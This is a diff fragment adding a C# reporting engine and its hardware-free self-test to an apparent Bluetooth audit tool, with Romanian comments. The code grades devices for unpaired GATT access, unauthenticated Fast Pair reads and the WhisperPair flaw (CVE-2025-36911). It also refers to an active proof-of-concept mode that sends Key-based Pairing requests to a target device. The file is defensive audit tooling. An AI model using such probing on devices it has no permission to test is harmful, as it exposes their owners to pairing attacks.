+    public ReportOptions Options { get; set; } = new();
+    public ReportSummary Summary { get; set; } = new();
+    public List<DeviceReport> Devices { get; set; } = new();
+}
+
+/// <summary>
+/// Reporting Engine (SRS-04): transformă rezultatele triajului și ale sondării
+/// active într-un raport JSON cu stări <c>Pass</c>/<c>Fail</c>/<c>Info</c> și o
+/// listă de riscuri. Nu emite RF și nu modifică starea dispozitivelor; doar
+/// serializează datele deja colectate.
+/// </summary>
+public static class ReportEngine
+{
+    private static readonly JsonSerializerOptions JsonOptions = new()
+    {
+        WriteIndented = true,
+        DefaultIgnoreCondition = JsonIgnoreCondition.WhenWritingNull,
+        Encoder = JavaScriptEncoder.UnsafeRelaxedJsonEscaping
+    };
+
+    public static AuditReport Build(
+        IEnumerable<BluetoothDeviceRecord> records,
+        ReconEngine recon,
+        ScanOptions options)
+    {
+        var deviceReports = new List<DeviceReport>();
+
+        foreach (var rec in records)
+        {
+            var target = recon.EvaluateRecord(rec);
+            var checks = BuildChecks(rec, target);
+            var risks = BuildRisks(rec, target)
+                .GroupBy(r => r.Id, StringComparer.OrdinalIgnoreCase)
+                .Select(g => g.First())
+                .ToList();
+
+            deviceReports.Add(new DeviceReport
+            {
+                MacAddress = target.MacAddress,
+                Name = target.Name,
+                Transport = target.Transport,
+                AddressKind = target.AddressKind,
+                Rssi = target.Rssi,
+                IsPaired = target.IsPaired,
+                Vendor = target.Vendor,
+                FirmwareRevision = target.FirmwareRevision,
+                LastScanMode = rec.LastScanMode,
+                ServiceUuids = target.ServiceUuids,
+                Checks = checks,
+                Risks = risks
+            });
+        }
+
+        deviceReports = deviceReports
+            .OrderByDescending(d => d.Risks.Count(r => r.Confirmed))
+            .ThenByDescending(d => d.Risks.Count)
+            .ThenByDescending(d => d.Rssi ?? -999)
+            .ToList();
+
+        var summary = new ReportSummary
+        {
+            Devices = deviceReports.Count,
+            DevicesWithRisks = deviceReports.Count(d => d.Risks.Count > 0),
+            Pass = deviceReports.Sum(d => d.Checks.Count(c => c.Status == CheckStatus.Pass)),
+            Fail = deviceReports.Sum(d => d.Checks.Count(c => c.Status == CheckStatus.Fail)),
+            Info = deviceReports.Sum(d => d.Checks.Count(c => c.Status == CheckStatus.Info)),
+            Risks = deviceReports.Sum(d => d.Risks.Count),
+            ConfirmedRisks = deviceReports.Sum(d => d.Risks.Count(r => r.Confirmed))
+        };
+
+        return new AuditReport
+        {
+            GeneratedAtUtc = DateTime.UtcNow,
+            Options = new ReportOptions
+            {
+                ScanSeconds = options.ScanSeconds,
+                ActiveScan = options.ActiveScan,
+                WhisperPoc = options.WhisperPoc,
+                Filter = string.IsNullOrWhiteSpace(options.ConnectFilter) ? null : options.ConnectFilter
+            },
+            Summary = summary,
+            Devices = deviceReports
+        };
+    }
+
+    public static async Task SaveAsync(AuditReport report, string path)
+    {
+        string? directory = Path.GetDirectoryName(path);
+        if (!string.IsNullOrEmpty(directory))
+            Directory.CreateDirectory(directory);
+
+        string json = JsonSerializer.Serialize(report, JsonOptions);
+        await File.WriteAllTextAsync(path, json);
+    }
+
+    private static List<ReportCheck> BuildChecks(BluetoothDeviceRecord rec, BluetoothTarget target)
+    {
+        var checks = new List<ReportCheck>
+        {
+            new()
+            {
+                Id = "RECON-DISCOVERY",
+                Title = "Dispozitiv observat",
+                Status = CheckStatus.Info,
+                Severity = "Info",
+                Evidence = $"Transport: {target.Transport}; AddressKind: {target.AddressKind}; " +
+                           $"RSSI: {(target.Rssi?.ToString() ?? "N/A")} dBm"
+            }
+        };
+
+        // Acces GATT fără pairing.
+        string? gatt = rec.Security?.GattAccess;
+        bool paired = rec.Security?.IsPaired ?? false;
+        if (string.Equals(gatt, "Success", StringComparison.OrdinalIgnoreCase) && !paired)
+        {
+            checks.Add(new ReportCheck
+            {
+                Id = "GATT-ACCESS-UNPAIRED",
+                Title = "GATT accesibil fără pairing",
+                Status = CheckStatus.Fail,
+                Severity = "High",
+                Evidence = "Enumerarea serviciilor GATT a reușit pe un dispozitiv neîmperecheat.",
+                Remediation = "Restrânge accesul GATT prin bonding/criptare și elimină serviciile nefolosite."
+            });
+        }
+        else if (string.Equals(gatt, "Success", StringComparison.OrdinalIgnoreCase))
+        {
+            checks.Add(new ReportCheck
+            {
+                Id = "GATT-ACCESS-UNPAIRED",
+                Title = "Acces GATT",
+                Status = CheckStatus.Pass,
+                Severity = "Info",
+                Evidence = "GATT accesibil, dar dispozitivul este împerecheat (protejat prin bonding)."
+            });
+        }
+        else if (!string.IsNullOrEmpty(gatt))
+        {
+            checks.Add(new ReportCheck
+            {
+                Id = "GATT-ACCESS-UNPAIRED",
+                Title = "Acces GATT",
+                Status = CheckStatus.Pass,
+                Severity = "Info",
+                Evidence = $"Acces GATT refuzat/indisponibil ({gatt})."
+            });
+        }
+        else
+        {
+            checks.Add(new ReportCheck
+            {
+                Id = "GATT-ACCESS-UNPAIRED",
+                Title = "Acces GATT",
+                Status = CheckStatus.Info,
+                Severity = "Info",
+                Evidence = "Nu s-a efectuat sondare activă GATT (rulează cu --active-scan)."
+            });
+        }
+
+        // Citire neautentificată pe serviciul Fast Pair.
+        bool hasFastPair = target.ServiceUuids.Any(u =>
+            u.Contains("fe2c", StringComparison.OrdinalIgnoreCase));
+        if (rec.Security?.FastPairUnauthenticatedReadConfirmed == true)
+        {
+            checks.Add(new ReportCheck
+            {
+                Id = "FASTPAIR-UNAUTH-READ",
+                Title = "Fast Pair accesibil fără autentificare",
+                Status = CheckStatus.Fail,
+                Severity = "High",
+                Evidence = "Citire reușită pe serviciul 0xFE2C fără pairing.",
+                Remediation = "Cere bonding înainte de expunerea serviciului Fast Pair."
+            });
+        }
+        else if (hasFastPair)
+        {
+            checks.Add(new ReportCheck
+            {
+                Id = "FASTPAIR-UNAUTH-READ",
+                Title = "Fast Pair prezent",
+                Status = CheckStatus.Pass,
+                Severity = "Info",
+                Evidence = "Serviciul 0xFE2C este expus, dar citirea necesită autentificare."
+            });
+        }
+        else
+        {
+            checks.Add(new ReportCheck
+            {
+                Id = "FASTPAIR-UNAUTH-READ",
+                Title = "Fast Pair",
+                Status = CheckStatus.Info,
+                Severity = "Info",
+                Evidence = "Serviciul Fast Pair (0xFE2C) nu a fost detectat."
+            });
+        }
+
+        // Confirmare activă WhisperPair (răspuns la Key-based Pairing).
+        if (rec.Security?.WhisperPairActiveConfirmed == true)
+        {
+            checks.Add(new ReportCheck
+            {
+                Id = "WHISPERPAIR-KBP",
+                Title = "WhisperPair confirmat activ",
+                Status = CheckStatus.Fail,
+                Severity = "Critical",
+                Evidence = "Providerul a răspuns la o cerere Key-based Pairing (0xFE2C1234) în afara modului de pairing.",
+                Remediation = "Actualizează firmware-ul și impune criptarea Key-based Pairing conform specificației Fast Pair."
+            });
+        }
+        else if (rec.LastScanMode.Contains("WhisperPoc", StringComparison.OrdinalIgnoreCase))
+        {
+            checks.Add(new ReportCheck
+            {
+                Id = "WHISPERPAIR-KBP",
+                Title = "WhisperPair",
+                Status = CheckStatus.Pass,
+                Severity = "Info",
+                Evidence = "PoC-ul a rulat, dar Providerul nu a răspuns; nu se declară vulnerabilitate."
+            });
+        }
+        else
+        {
+            checks.Add(new ReportCheck
+            {
+                Id = "WHISPERPAIR-KBP",
+                Title = "WhisperPair",
+                Status = CheckStatus.Info,
+                Severity = "Info",
+                Evidence = "Netestat activ (rulează cu --whisper-poc=<MAC>)."
+            });
+        }
+
+        // Ipotezele din motorul de reguli: nu sunt confirmări prin ele însele.
+        foreach (var h in target.Hypotheses.OrderByDescending(x => x.Confidence))
+        {
+            checks.Add(new ReportCheck
+            {
+                Id = $"RULE-{h.RuleId}",
+                Title = h.Name,
+                Status = CheckStatus.Info,
+                Severity = SeverityFor(h.Confidence),
+                Evidence = $"[{h.Confidence}] {string.Join("; ", h.MatchedSignals)}",
+                Remediation = string.IsNullOrWhiteSpace(h.Remediation) ? null : h.Remediation
+            });
+        }
+
+        return checks;
+    }
+
+    private static IEnumerable<ReportRisk> BuildRisks(BluetoothDeviceRecord rec, BluetoothTarget target)
+    {
+        foreach (var h in target.Hypotheses.OrderByDescending(x => x.Confidence))
+        {
+            yield return new ReportRisk
+            {
+                Id = h.RuleId,
+                Cve = h.Cve,
+                Title = h.Name,
+                Severity = SeverityFor(h.Confidence),
+                Confidence = h.Confidence.ToString(),
+                Confirmed = false,
+                Signals = h.MatchedSignals,
+                Remediation = string.IsNullOrWhiteSpace(h.Remediation) ? null : h.Remediation
+            };
+        }
+
+        if (rec.Security?.WhisperPairActiveConfirmed == true)
+        {
+            yield return new ReportRisk
+            {
+                Id = "WHISPERPAIR-CONFIRMED",
+                Cve = "CVE-2025-36911",
+                Title = "WhisperPair confirmat activ (Key-based Pairing)",
+                Severity = "Critical",
+                Confidence = "Confirmat",
+                Confirmed = true,
+                Signals = new List<string>
+                {
+                    "Răspuns primit la cerere Key-based Pairing (0xFE2C1234)",
+                    "Dispozitivul nu era în modul de pairing"
+                },
+                Remediation = "Actualizează firmware-ul; impune ECDH + AES conform specificației Fast Pair."
+            };
+        }
+
+        if (rec.Security?.FastPairUnauthenticatedReadConfirmed == true)
+        {
+            yield return new ReportRisk
+            {
+                Id = "FASTPAIR-UNAUTH-READ",
+                Cve = "CVE-2025-36911",
+                Title = "Serviciu Fast Pair accesibil fără autentificare",
+                Severity = "High",
+                Confidence = "Confirmat",
+                Confirmed = true,
+                Signals = new List<string> { "Citire reușită pe 0xFE2C fără pairing" },
+                Remediation = "Cere bonding înainte de expunerea serviciului Fast Pair."
+            };
+        }
+
+        if (rec.Security != null &&
+            string.Equals(rec.Security.GattAccess, "Success", StringComparison.OrdinalIgnoreCase) &&
+            !rec.Security.IsPaired)
+        {
+            yield return new ReportRisk
+            {
+                Id = "OPEN-GATT",
+                Title = "GATT accesibil fără pairing",
+                Severity = "High",
+                Confidence = "Confirmat",
+                Confirmed = true,
+                Signals = new List<string> { "Enumerare GATT reușită pe dispozitiv neîmperecheat" },
+                Remediation = "Restrânge accesul GATT prin bonding/criptare."
+            };
+        }
+    }
+
+    private static string SeverityFor(TriageConfidence confidence) => confidence switch
+    {
+        TriageConfidence.Probabil => "High",
+        TriageConfidence.Candidat => "Medium",
+        TriageConfidence.NeevaluabilFaraTestActiv => "Low",
+        _ => "Info"
+    };
+}
+```
+
+"\alpha01\Reporting\ReportSelfTest.cs"
+```csharp
+using System;
+using System.Collections.Generic;
+using System.Linq;
+using System.Text.Json;
+
+namespace BluetoothAuditor;
+
+/// <summary>
+/// Teste deterministe, fără hardware, pentru Reporting Engine (SRS-04).
+/// Construiesc un dispozitiv sintetic cu dovezi active confirmate și verifică
+/// stările <c>Pass</c>/<c>Fail</c>/<c>Info</c>, riscurile și validitatea JSON.
+/// </summary>
+public static class ReportSelfTest
+{
+    public static IReadOnlyList<string> Run()
+    {
+        var results = new List<string>();
+
+        var record = new BluetoothDeviceRecord
+        {
+            MacAddress = "C4022CE2AD64",
+            Name = "Test Device",
+            Vendor = "TestVendor",
+            LastScanMode = "Active(WhisperPoc)",
+            Advertisement = new PassiveAdvertisementSnapshot
+            {
+                LastRssi = -50,
+                AddressKind = "Random-Static",
+                Connectable = true
+            },
+            Security = new PassiveSecurityInfo
+            {
+                Transport = BluetoothTransport.BleAdvertising,
+                IsPaired = false,
+                GattAccess = "Success",
+                FastPairUnauthenticatedReadConfirmed = true,
+                WhisperPairActiveConfirmed = true
+            }
+        };
+        record.Security.ExposedServices.Add("0000fe2c-0000-1000-8000-00805f9b34fb");
+
+        var recon = new ReconEngine(new List<VulnerabilityRule>());
+        var options = ScanOptions.Parse(new[] { "--report" }).Options;
+        var report = ReportEngine.Build(new[] { record }, recon, options);
+
+        Check(results, "report.devices", report.Summary.Devices == 1);
+        Check(results, "report.fail.count", report.Summary.Fail >= 3);
+        Check(results, "report.confirmed.risks", report.Summary.ConfirmedRisks >= 3);
+        Check(results, "report.whisper.risk",
+            report.Devices[0].Risks.Any(r =>
+                r.Id == "WHISPERPAIR-CONFIRMED" && r.Confirmed && r.Severity == "Critical"));
+        Check(results, "report.fastpair.risk",
+            report.Devices[0].Risks.Any(r => r.Id == "FASTPAIR-UNAUTH-READ" && r.Confirmed));
+        Check(results, "report.open.gatt.risk",
+            report.Devices[0].Risks.Any(r => r.Id == "OPEN-GATT" && r.Confirmed));
+        Check(results, "report.status.mix",
+            report.Devices[0].Checks.Any(c => c.Status == CheckStatus.Fail) &&
+            report.Devices[0].Checks.Any(c => c.Status == CheckStatus.Info));
+
+        string json = JsonSerializer.Serialize(report);
+        using var doc = JsonDocument.Parse(json);
+        Check(results, "report.json.valid",
+            doc.RootElement.TryGetProperty("Summary", out _) &&
+            doc.RootElement.TryGetProperty("Devices", out _));
+
+        // Un dispozitiv fără dovezi active nu trebuie să producă Fail.
+        var clean = new BluetoothDeviceRecord
+        {
+            MacAddress = "AABBCCDDEEFF",
+            Name = "Clean Device",
+            Security = new PassiveSecurityInfo { IsPaired = true, GattAccess = "Success" }
+        };
+        var cleanReport = ReportEngine.Build(new[] { clean }, recon, options);
+        Check(results, "report.clean.no.fail", cleanReport.Summary.Fail == 0);
+
+        return results;
+    }
+
+    private static void Check(List<string> results, string name, bool ok)
+    {
+        results.Add($"{(ok ? "OK  " : "FAIL")} {name}");
+    }
+}
+```
 ```
 
 "\alpha01\Utils\NameHelper.cs"
